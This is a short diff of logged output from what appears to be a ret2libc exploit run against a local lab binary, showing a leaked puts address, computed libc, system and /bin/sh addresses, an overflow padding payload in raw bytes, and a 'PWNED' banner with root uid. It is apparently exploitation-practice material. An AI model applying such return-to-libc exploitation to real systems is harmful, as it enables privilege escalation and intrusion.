@@ -21,14 +21,14 @@ Stripped:   No
 [x] Starting local process '/lab/targets/ret2libc3'
 [+] Starting local process '/lab/targets/ret2libc3': pid 164
 [*] 尝试次数     = 1
-[*] leaked puts  = 0xf7d0eed0
-[*] libc_base    = 0xf7c9a000
-[*] system       = 0xf7ce6920
-[*] /bin/sh      = 0xf7e4ffaa
-����
+[*] leaked puts  = 0xf7d54ed0
+[*] libc_base    = 0xf7ce0000
+[*] system       = 0xf7d2c920
+[*] /bin/sh      = 0xf7e95faa
+�U��
 [*] leak_helper
 No system(), no /bin/sh. You have to leak libc first.
-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA i��ﾭު���
+AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA ���ﾭު_��
 === PWNED ===
 uid=0(root) gid=0(root) groups=0(root)
 /lab/exp
